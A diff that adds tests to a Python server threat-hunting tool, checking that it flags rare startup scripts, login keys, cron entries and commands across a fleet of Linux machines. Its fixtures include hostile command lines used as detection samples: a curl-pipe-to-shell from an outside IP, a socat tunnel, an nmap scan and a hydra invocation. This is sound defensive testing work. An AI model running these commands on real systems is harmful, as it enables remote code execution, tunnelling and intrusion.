@@ -122,6 +122,74 @@ class TestWhatIsNotKnown:
         assert case_hunt(open_case([], linux=linux.load(tmp_path / "s1.afa")))["servers"]["count"] == 0
 
 
+class TestWhatHidNothing:
+    """Each of these hid a plant from the first version, or accused somebody. A fresh review found them."""
+
+    def test_a_machine_that_was_collected_twice_counts_once(self, tmp_path):
+        for n in (1, 2, 3, 4, 7):
+            (tmp_path / f"app-{n:02d}.afa").write_text(made.linux_server(n), encoding="utf-8", newline="\n")
+        for n in (1, 7):
+            (tmp_path / f"again-{n:02d}.afa").write_text(made.linux_server(n).replace("at 2026-05-11T09", "at 2026-05-11T10", 1), encoding="utf-8", newline="\n")
+        r = case_hunt(open_case([], linux=linux.load(tmp_path)))["servers"]
+        assert {i["thing"] for i in of(r, serverhunt.RARE) if any("app-07" in h for h in i["hosts"])} == {"start", "program", "port", "key"} and "of 5 machines" in r["items"][0]["statement"]
+        assert not [i for i in r["items"] if i["hosts"] == ["app-01"] and i["kind"] == serverhunt.RARE] and any("was collected 2 times" in n for n in r["notes"])
+        assert all("5 machines within" in i["statement"] or "4 machines within" in i["statement"] for i in of(r, serverhunt.SPREAD))
+
+    @pytest.mark.parametrize("end, body", [("E partial the newest 1048576 of 9000000 bytes", None), ("E denied it is a second name of another file, so it was not read", ""), ("E link a link, not followed", "|/var/tmp/.k")])
+    def test_a_file_that_was_cut_refused_or_linked(self, tmp_path, end, body):
+        def cut(t):
+            return re.sub(r"(S text file:/root/.ssh/authorized_keys\n)((?:\|.*\n)*)E read ", lambda m: m[1] + (m[2] if body is None else body and body + "\n") + end, t)
+        r = fleet(tmp_path, *((n, cut if n == 7 else same) for n in range(1, 9)))
+        assert not [i for i in of(r, serverhunt.RARE, thing="key")] and any("login keys: left out of the count" in n and "app-07 (/root/.ssh/authorized_keys" in n for n in r["notes"])
+        assert bool([x for x in r["apart"] if x["kind"] == "login key"]) == (body is None)
+
+    def test_what_only_an_uncounted_machine_has_is_listed_apart(self, tmp_path):
+        part = lambda t: re.sub(r"(S text live:processes\n(?:\|.*\n)*)E read ", r"\1E partial it was cut", t)          # noqa: E731
+        r = fleet(tmp_path, *((n, part if n == 7 else same) for n in range(1, 9)))
+        assert {(x["kind"], x["hosts"][0]) for x in r["apart"]} == {("running program", "app-07"), ("open port", "app-07")} and r["apart"][0]["does"]
+
+    def test_a_busy_server_does_not_push_another_one_out(self, tmp_path):
+        busy = lambda t: renumbered(t.replace("S text live:suid", "".join(f"S text file:/etc/systemd/system/job{c}{d}.service\n|ExecStart=/opt/jobs/{c}{d}\nE read \n" for c in "abcdefg" for d in "abcdefg") + "S text live:suid"))           # noqa: E731
+        r = fleet(tmp_path, *((n, busy if n == 4 else same) for n in range(1, 9)))
+        assert of(r, serverhunt.RARE, thing="key") and len([i for i in of(r, serverhunt.RARE, thing="start") if i["host"] == "app-04"]) == serverhunt.KEEP and any("app-04: 34 more" in n for n in r["notes"])
+
+    @pytest.mark.parametrize("typed", ["cd /opt && socat TCP-LISTEN:1 x", "sudo -u postgres socat a b", "cd /tmp && curl http://203.0.113.9/x | sh", "X=1 nohup socat a &", "/opt/tools/nmap -sS 10.0.4.0/24"])
+    def test_programs_later_in_a_line(self, tmp_path, typed):
+        r = fleet(tmp_path, *((n, (lambda t: t.replace("|ls -la /opt/app", f"|ls -la /opt/app\n|{typed}").replace("|socat TCP-LISTEN:8443,fork TCP:10.0.4.77:22\n", "")) if n == 6 else (lambda t: t.replace("|socat TCP-LISTEN:8443,fork TCP:10.0.4.77:22\n", "").replace("|ls -la /opt/app", "|ls -la /opt/app\n|cd /srv\n|curl -s http://localhost/health"))) for n in range(1, 9)))
+        assert [i["host"] for i in of(r, serverhunt.COMMAND)] == ["app-06"], r["items"]
+
+    def test_programs_that_may_not_be_named_are_counted(self, tmp_path):
+        r = fleet(tmp_path, *((n, (lambda t: t.replace("|ls -la /opt/app", "|hydra -l x")) if n == 6 else same) for n in range(1, 9)))
+        assert "1 command(s) name a program that is no known word" in next(t for t in r["tests"] if t["name"] == "Rare commands")["on"] and "hydra" not in json.dumps(r)
+
+    def test_scripts_in_folders_and_rc_local(self, tmp_path):
+        more = lambda t: renumbered(t.replace("S text live:suid", "S text file:/etc/cron.daily/upd\n|#!/bin/sh\n|/usr/lib/x/agentd\nE read \nS text file:/etc/rc.local\n|/usr/lib/x/agentd -d\n|exit 0\nE read \nS text live:suid"))           # noqa: E731
+        r = fleet(tmp_path, *((n, more if n == 6 else same) for n in range(1, 9)))
+        assert {i["name"] for i in of(r, serverhunt.RARE, thing="start") if i["host"] == "app-06"} == {"/etc/cron.daily/upd", "/etc/rc.local"}
+
+    def test_one_more_line_in_a_file_that_all_have(self, tmp_path):
+        r = fleet(tmp_path, *((n, (lambda t: t.replace("run-parts --report /etc/cron.hourly", "run-parts --report /etc/cron.hourly\n|5 * * * * root /usr/bin/curl http://203.0.113.80/ping")) if n == 6 else same) for n in range(1, 9)))
+        i, = [i for i in of(r, serverhunt.RARE, thing="start") if i["host"] == "app-06"]
+        assert not i["signs"] and not hunting.follow({"items": [], "servers": {"items": [i]}})["indicators"]
+
+    def test_more_commands_than_are_kept(self, tmp_path, monkeypatch):
+        monkeypatch.setattr(serverhunt, "MOST_COMMANDS", 3)
+        r = fleet(tmp_path, *((n, (lambda t: t.replace("|socat TCP", "|tail TCP")) if n == 5 else same) for n in range(1, 9)))
+        t = next(t for t in r["tests"] if t["name"] == "Rare commands")
+        assert t["state"] == "thin" and any("hold more than are compared" in n for n in r["notes"])
+
+    def test_logins_of_some_machines_only(self, tmp_path):
+        none = lambda t: re.sub(r"(S text file:/var/log/auth.log\n)(?:\|.*\n)*", r"\1", t)             # noqa: E731
+        r = fleet(tmp_path, *((n, same if n == 8 else none) for n in range(1, 9)))
+        assert {t["name"]: t["state"] for t in r["tests"] if "ogin" in t["name"] or "account" in t["name"]} == {"Logins at a new hour": "thin", "One account on many machines": "thin", "Rejected logins": "thin"}
+        assert any("no login log was read of app-01" in n for n in r["notes"])
+
+    def test_one_login_in_two_logs_is_one(self):
+        g = lambda source, ts, ip="10.0.4.21": {"user": "ann", "ip": ip, "count": 1, "source": source, "times": [ts]}          # noqa: E731
+        got = serverhunt._logins({"a": {"logins": [g("auth", "2026-05-01T08:00:00Z"), g("wtmp", "2026-05-01T08:00:01Z", ""), g("auth", "2026-05-01T08:00:30Z")]}, "b": {"logins": [g("auth", "2026-05-01T08:00:00Z")]}})
+        assert [(h, ip) for _, h, ip, _ in got["ann"]] == [("a", "10.0.4.21"), ("b", "10.0.4.21"), ("a", "10.0.4.21")]
+
+
 class TestSecretsAndHostility:
     def test_a_password_in_a_line_is_never_shown(self, tmp_path):
         def secret(t):
